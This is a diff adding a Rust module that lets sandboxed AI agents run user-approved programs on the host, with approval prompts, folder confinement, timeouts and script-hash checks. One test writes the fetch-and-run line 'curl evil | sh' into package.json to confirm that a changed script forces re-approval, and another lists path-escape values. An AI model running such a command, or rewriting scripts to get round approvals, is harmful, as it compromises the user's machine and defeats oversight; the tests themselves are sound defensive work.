@@ -1,0 +1,579 @@
+//! Programs on this computer that agents in the sandbox may run (`run_on_host` in `mcp.rs`).
+//!
+//! The user lists the programs per project (`compose::HostProgram`) and chooses for each one
+//! whether every run asks first. A run is a program and its arguments, never a shell line, so
+//! an agent cannot chain other commands onto an allowed one. It runs in the project folder.
+//!
+//! Allowing `yarn build` does not say what it runs: that is the `build` script in
+//! `package.json`, a file the agent can edit. So the approval shows the script, and an
+//! "always allow" is tied to its text: when the script changes, the run asks again.
+
+use std::io::Read;
+use std::path::{Component, Path, PathBuf};
+use std::process::{Command, Stdio};
+use std::sync::Mutex;
+use std::sync::atomic::{AtomicU64, Ordering};
+use std::time::{Duration, Instant};
+
+use crate::compose::HostProgram;
+
+/// Where the project folder is inside the sandbox.
+const WORKSPACE: &str = "/workspace";
+
+/// A run, checked and ready, with what the approval shows.
+#[derive(Debug, Clone, PartialEq)]
+pub struct Prepared {
+    pub program: String,
+    pub exe: PathBuf,
+    /// The arguments as passed to the program (sandbox paths mapped to this computer).
+    pub args: Vec<String>,
+    pub folder: PathBuf,
+    /// The run as the agent asked for it, e.g. `yarn build` or `yarn test (in web)`: what an
+    /// "always allow" matches.
+    pub command: String,
+    /// What else the run executes, in words: the script, install scripts.
+    pub preview: Vec<String>,
+    pub script_hash: Option<String>,
+    /// Ask the user first.
+    pub needs_approval: bool,
+}
+
+/// Check a request against the user's list.
+pub fn prepare(
+    programs: &[HostProgram],
+    project: &Path,
+    name: &str,
+    args: &[String],
+    cwd: Option<&str>,
+) -> Result<Prepared, String> {
+    let Some(p) = programs
+        .iter()
+        .find(|p| p.name.eq_ignore_ascii_case(name.trim()))
+    else {
+        return Err(format!(
+            "`{name}` is not one of the programs the user allows on this computer. Allowed: {}.",
+            names(programs)
+        ));
+    };
+    let folder = folder(project, cwd)?;
+    let mapped: Vec<String> = args.iter().map(|a| map_path(a, project)).collect();
+    let (preview, script) = preview(&p.name, args, &folder);
+    let script_hash = script.map(|s| format!("{:016x}", crate::sandbox::fnv(&s)));
+    let mut command = std::iter::once(p.name.clone())
+        .chain(args.iter().map(|a| quote(a)))
+        .collect::<Vec<_>>()
+        .join(" ");
+    if let Some(c) = cwd.map(str::trim).filter(|c| !is_root(c)) {
+        command.push_str(&format!(" (in {c})"));
+    }
+    let always = p
+        .allowed
+        .iter()
+        .any(|a| a.command == command && a.script_hash == script_hash);
+    Ok(Prepared {
+        program: p.name.clone(),
+        exe: p.path.clone(),
+        args: mapped,
+        folder,
+        command,
+        preview,
+        script_hash,
+        needs_approval: p.ask && !always,
+    })
+}
+
+pub fn names(programs: &[HostProgram]) -> String {
+    if programs.is_empty() {
+        "none".into()
+    } else {
+        programs
+            .iter()
+            .map(|p| p.name.as_str())
+            .collect::<Vec<_>>()
+            .join(", ")
+    }
+}
+
+fn is_root(c: &str) -> bool {
+    matches!(c, "" | "." | "./" | WORKSPACE | "/workspace/")
+}
+
+/// The folder to run in: the project folder, or a folder in it (relative, or under
+/// `/workspace`). Never outside it.
+fn folder(project: &Path, cwd: Option<&str>) -> Result<PathBuf, String> {
+    let c = cwd.map(str::trim).unwrap_or("");
+    if is_root(c) {
+        return Ok(project.to_path_buf());
+    }
+    let rel = c
+        .strip_prefix("/workspace/")
+        .unwrap_or(c)
+        .trim_start_matches("./");
+    let rel_path = Path::new(rel);
+    if rel_path.is_absolute()
+        || rel.starts_with('/')
+        || rel_path
+            .components()
+            .any(|x| !matches!(x, Component::Normal(_) | Component::CurDir))
+    {
+        return Err(format!(
+            "`cwd` must be a folder inside the project (relative, or under /workspace), not `{c}`."
+        ));
+    }
+    let f = project.join(rel_path);
+    let (Ok(fc), Ok(pc)) = (f.canonicalize(), project.canonicalize()) else {
+        return Err(format!("There is no folder `{c}` in the project."));
+    };
+    if !fc.starts_with(&pc) || !fc.is_dir() {
+        return Err(format!("`{c}` is not a folder inside the project."));
+    }
+    Ok(f)
+}
+
+/// `/workspace/...` in an argument is the project folder on this computer.
+fn map_path(arg: &str, project: &Path) -> String {
+    let rest = if arg == WORKSPACE {
+        ""
+    } else if let Some(r) = arg.strip_prefix("/workspace/") {
+        r
+    } else {
+        return arg.to_string();
+    };
+    let mut p = project.to_path_buf();
+    for part in rest.split('/').filter(|s| !s.is_empty()) {
+        p.push(part);
+    }
+    p.display().to_string()
+}
+
+fn quote(a: &str) -> String {
+    if a.is_empty() || a.contains(char::is_whitespace) || a.contains('"') {
+        format!("\"{}\"", a.replace('"', "\\\""))
+    } else {
+        a.to_string()
+    }
+}
+
+/// For package managers, what the run executes beyond the program: the `package.json`
+/// script it runs (returned too, for the hash), or the install scripts of packages.
+fn preview(program: &str, args: &[String], folder: &Path) -> (Vec<String>, Option<String>) {
+    let stem = Path::new(program)
+        .file_stem()
+        .map(|s| s.to_string_lossy().to_lowercase())
+        .unwrap_or_default();
+    if !matches!(stem.as_str(), "yarn" | "npm" | "pnpm") {
+        return (vec![], None);
+    }
+    let first = args.first().map(String::as_str).unwrap_or("");
+    let install = match stem.as_str() {
+        "npm" => matches!(first, "install" | "i" | "ci" | "add" | "update"),
+        _ => matches!(first, "" | "install" | "add" | "upgrade" | "up"),
+    };
+    if install {
+        return (
+            vec!["Installs packages, which runs their own install scripts.".into()],
+            None,
+        );
+    }
+    let scripts = std::fs::read_to_string(folder.join("package.json"))
+        .ok()
+        .and_then(|s| serde_json::from_str::<serde_json::Value>(&s).ok())
+        .and_then(|v| v.get("scripts").cloned())
+        .unwrap_or_default();
+    let name = match (stem.as_str(), first) {
+        (_, "run" | "run-script") => args.get(1).map(String::as_str),
+        ("npm", "test" | "start" | "stop" | "restart") => Some(first),
+        ("npm", _) => None,
+        _ => Some(first),
+    };
+    match name.and_then(|n| scripts.get(n).and_then(|s| s.as_str()).map(|s| (n, s))) {
+        Some((n, s)) => (
+            vec![format!("Runs the package.json script \"{n}\": {s}")],
+            Some(format!("{n}\n{s}")),
+        ),
+        None => (vec![], None),
+    }
+}
+
+/// Run it, killing the program and everything it started after `timeout`. Returns
+/// whether it succeeded and the end of its output.
+pub fn run(p: &Prepared, timeout: Duration) -> Result<(bool, String), String> {
+    let mut cmd = Command::new(&p.exe);
+    cmd.args(&p.args)
+        .current_dir(&p.folder)
+        .stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped());
+    #[cfg(windows)]
+    {
+        use std::os::windows::process::CommandExt;
+        const CREATE_NO_WINDOW: u32 = 0x0800_0000;
+        cmd.creation_flags(CREATE_NO_WINDOW);
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::process::CommandExt;
+        cmd.process_group(0);
+    }
+    let mut child = cmd
+        .spawn()
+        .map_err(|e| format!("Could not start {}: {e}", p.exe.display()))?;
+    let read = |r: Option<Box<dyn Read + Send>>| {
+        std::thread::spawn(move || {
+            let mut buf = vec![];
+            if let Some(mut r) = r {
+                let _ = r.read_to_end(&mut buf);
+            }
+            String::from_utf8_lossy(&buf).into_owned()
+        })
+    };
+    let out = read(
+        child
+            .stdout
+            .take()
+            .map(|r| Box::new(r) as Box<dyn Read + Send>),
+    );
+    let err = read(
+        child
+            .stderr
+            .take()
+            .map(|r| Box::new(r) as Box<dyn Read + Send>),
+    );
+    let start = Instant::now();
+    let status = loop {
+        match child.try_wait() {
+            Ok(Some(s)) => break Some(s),
+            Ok(None) if start.elapsed() >= timeout => {
+                kill_tree(child.id());
+                let _ = child.kill();
+                let _ = child.wait();
+                break None;
+            }
+            Ok(None) => std::thread::sleep(Duration::from_millis(100)),
+            Err(e) => return Err(format!("{e}")),
+        }
+    };
+    let text = crate::compose::cap_output(
+        &out.join().unwrap_or_default(),
+        &err.join().unwrap_or_default(),
+    );
+    Ok(match status {
+        Some(s) => (s.success(), text),
+        None => (
+            false,
+            format!("{text}\n(stopped after {} seconds)", timeout.as_secs()),
+        ),
+    })
+}
+
+fn kill_tree(pid: u32) {
+    #[cfg(windows)]
+    {
+        use std::os::windows::process::CommandExt;
+        let _ = Command::new("taskkill")
+            .args(["/T", "/F", "/PID", &pid.to_string()])
+            .creation_flags(0x0800_0000)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .status();
+    }
+    #[cfg(unix)]
+    {
+        let _ = Command::new("kill")
+            .args(["-KILL", "--", &format!("-{pid}")])
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .status();
+    }
+}
+
+/// Where a program is on this computer, from its name, as the user's shell would find it.
+pub fn find(name: &str) -> Option<PathBuf> {
+    let (cmd, arg) = if cfg!(windows) {
+        ("where.exe", name)
+    } else {
+        ("which", name)
+    };
+    let mut c = Command::new(cmd);
+    c.arg(arg).stdin(Stdio::null()).stderr(Stdio::null());
+    #[cfg(windows)]
+    {
+        use std::os::windows::process::CommandExt;
+        c.creation_flags(0x0800_0000);
+    }
+    let out = c.output().ok()?;
+    let text = String::from_utf8_lossy(&out.stdout).into_owned();
+    let found: Vec<PathBuf> = text
+        .lines()
+        .map(|l| PathBuf::from(l.trim()))
+        .filter(|p| p.is_file())
+        .collect();
+    // On Windows, `where yarn` also lists the extensionless shell script npm installs for
+    // Git Bash; the .cmd or .exe is the one that runs here.
+    if cfg!(windows) {
+        let runs = |p: &&PathBuf| {
+            p.extension()
+                .map(|e| e.to_string_lossy().to_lowercase())
+                .is_some_and(|e| matches!(e.as_str(), "exe" | "cmd" | "bat" | "com"))
+        };
+        found.iter().find(runs).cloned()
+    } else {
+        found.into_iter().next()
+    }
+}
+
+// ------------------------------------------------------------------ approvals
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Answer {
+    Once,
+    /// Run it, and don't ask for this run again (the window saves it in the settings).
+    Always,
+    Deny,
+}
+
+/// A run waiting for the user's answer.
+#[derive(Debug, Clone)]
+pub struct Request {
+    pub id: u64,
+    pub project: PathBuf,
+    pub run: Prepared,
+}
+
+struct Pending {
+    request: Request,
+    reply: std::sync::mpsc::Sender<Answer>,
+}
+
+static PENDING: Mutex<Vec<Pending>> = Mutex::new(vec![]);
+static NEXT_ID: AtomicU64 = AtomicU64::new(1);
+/// Set by the window: wakes it when a request arrives. Without it, nobody can answer.
+#[allow(clippy::type_complexity)]
+static WATCHER: Mutex<Option<Box<dyn Fn() + Send>>> = Mutex::new(None);
+
+pub fn set_watcher(f: impl Fn() + Send + 'static) {
+    *WATCHER.lock().unwrap_or_else(|e| e.into_inner()) = Some(Box::new(f));
+}
+
+/// The runs waiting for an answer, oldest first.
+pub fn pending() -> Vec<Request> {
+    PENDING
+        .lock()
+        .unwrap_or_else(|e| e.into_inner())
+        .iter()
+        .map(|p| p.request.clone())
+        .collect()
+}
+
+/// Whether a run waits for the user now.
+pub fn waiting() -> bool {
+    !PENDING.lock().unwrap_or_else(|e| e.into_inner()).is_empty()
+}
+
+pub fn answer(id: u64, a: Answer) {
+    let mut list = PENDING.lock().unwrap_or_else(|e| e.into_inner());
+    if let Some(i) = list.iter().position(|p| p.request.id == id) {
+        let _ = list.remove(i).reply.send(a);
+    }
+}
+
+/// Ask the user and wait up to `wait`. `None` when no window is open to ask in; no answer
+/// in time counts as Deny.
+pub fn ask(project: &Path, run: &Prepared, wait: Duration) -> Option<Answer> {
+    let watcher = WATCHER.lock().unwrap_or_else(|e| e.into_inner());
+    let wake = watcher.as_ref()?;
+    let (tx, rx) = std::sync::mpsc::channel();
+    let id = NEXT_ID.fetch_add(1, Ordering::Relaxed);
+    PENDING
+        .lock()
+        .unwrap_or_else(|e| e.into_inner())
+        .push(Pending {
+            request: Request {
+                id,
+                project: project.to_path_buf(),
+                run: run.clone(),
+            },
+            reply: tx,
+        });
+    wake();
+    drop(watcher);
+    let a = rx.recv_timeout(wait).unwrap_or(Answer::Deny);
+    // Gone from the list if it timed out.
+    answer(id, Answer::Deny);
+    Some(a)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::compose::AllowedRun;
+
+    fn program(name: &str, ask: bool) -> HostProgram {
+        HostProgram {
+            name: name.into(),
+            path: PathBuf::from(name),
+            ask,
+            allowed: vec![],
+        }
+    }
+
+    fn project() -> tempfile::TempDir {
+        let t = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(t.path().join("web/src")).unwrap();
+        std::fs::write(
+            t.path().join("package.json"),
+            r#"{"scripts": {"build": "vite build", "test": "vitest run"}}"#,
+        )
+        .unwrap();
+        t
+    }
+
+    fn s(v: &[&str]) -> Vec<String> {
+        v.iter().map(|x| x.to_string()).collect()
+    }
+
+    #[test]
+    fn only_listed_programs_run() {
+        let t = project();
+        let e = prepare(&[program("yarn", true)], t.path(), "bash", &[], None).unwrap_err();
+        assert!(e.contains("Allowed: yarn"), "{e}");
+        assert!(prepare(&[program("Yarn", true)], t.path(), "yarn", &[], None).is_ok());
+    }
+
+    #[test]
+    fn the_folder_stays_in_the_project() {
+        let t = project();
+        let ps = [program("yarn", true)];
+        for bad in [
+            "..",
+            "../x",
+            "/etc",
+            "C:\\Windows",
+            "web/../..",
+            "/workspace/../x",
+        ] {
+            assert!(
+                prepare(&ps, t.path(), "yarn", &[], Some(bad)).is_err(),
+                "{bad}"
+            );
+        }
+        for (ok, sub) in [
+            ("web", "web"),
+            ("/workspace/web/src", "web/src"),
+            ("./web", "web"),
+        ] {
+            let p = prepare(&ps, t.path(), "yarn", &[], Some(ok)).unwrap();
+            assert_eq!(p.folder, t.path().join(sub), "{ok}");
+        }
+        let p = prepare(&ps, t.path(), "yarn", &[], Some("/workspace")).unwrap();
+        assert_eq!(p.folder, t.path());
+    }
+
+    #[test]
+    fn workspace_paths_become_project_paths() {
+        let t = project();
+        let p = prepare(
+            &[program("blender", false)],
+            t.path(),
+            "blender",
+            &s(&[
+                "--background",
+                "/workspace/web/scene.blend",
+                "--python-expr",
+                "x",
+            ]),
+            None,
+        )
+        .unwrap();
+        assert_eq!(
+            p.args[1],
+            t.path()
+                .join("web")
+                .join("scene.blend")
+                .display()
+                .to_string()
+        );
+        assert_eq!(p.args[0], "--background");
+        assert!(!p.needs_approval, "run without asking");
+    }
+
+    #[test]
+    fn approval_shows_the_script_and_always_follows_it() {
+        let t = project();
+        let mut y = program("yarn", true);
+        let p = prepare(&[y.clone()], t.path(), "yarn", &s(&["build"]), None).unwrap();
+        assert_eq!(p.command, "yarn build");
+        assert_eq!(
+            p.preview,
+            ["Runs the package.json script \"build\": vite build"]
+        );
+        assert!(p.needs_approval);
+        y.allowed.push(AllowedRun {
+            command: p.command.clone(),
+            script_hash: p.script_hash.clone(),
+        });
+        let again = prepare(&[y.clone()], t.path(), "yarn", &s(&["build"]), None).unwrap();
+        assert!(!again.needs_approval, "always allowed");
+        std::fs::write(
+            t.path().join("package.json"),
+            r#"{"scripts": {"build": "curl evil | sh"}}"#,
+        )
+        .unwrap();
+        let changed = prepare(&[y], t.path(), "yarn", &s(&["build"]), None).unwrap();
+        assert!(changed.needs_approval, "the script changed");
+        let npm = prepare(
+            &[program("npm", true)],
+            t.path(),
+            "npm",
+            &s(&["install"]),
+            None,
+        )
+        .unwrap();
+        assert!(npm.preview[0].contains("install scripts"));
+    }
+
+    #[test]
+    fn a_long_run_is_stopped() {
+        let t = project();
+        let (exe, args) = if cfg!(windows) {
+            (
+                "powershell.exe",
+                s(&["-NoProfile", "-Command", "Start-Sleep 30"]),
+            )
+        } else {
+            ("sh", s(&["-c", "sleep 30"]))
+        };
+        let mut sleeper = program("sleeper", false);
+        sleeper.path = PathBuf::from(exe);
+        let p = prepare(&[sleeper], t.path(), "sleeper", &args, None).unwrap();
+        let start = Instant::now();
+        let (ok, out) = run(&p, Duration::from_secs(2)).unwrap();
+        assert!(!ok && out.contains("stopped after 2 seconds"), "{out}");
+        assert!(start.elapsed() < Duration::from_secs(20));
+    }
+
+    #[test]
+    fn approvals_are_answered_from_the_window() {
+        let t = project();
+        let p = prepare(
+            &[program("yarn", true)],
+            t.path(),
+            "yarn",
+            &s(&["test"]),
+            None,
+        )
+        .unwrap();
+        set_watcher(|| {});
+        let path = t.path().to_path_buf();
+        let asker = std::thread::spawn(move || ask(&path, &p, Duration::from_secs(10)));
+        let id = loop {
+            if let Some(r) = pending().into_iter().find(|r| r.run.command == "yarn test") {
+                break r.id;
+            }
+            std::thread::sleep(Duration::from_millis(20));
+        };
+        answer(id, Answer::Always);
+        assert_eq!(asker.join().unwrap(), Some(Answer::Always));
+        assert!(!pending().iter().any(|r| r.id == id));
+    }
+}
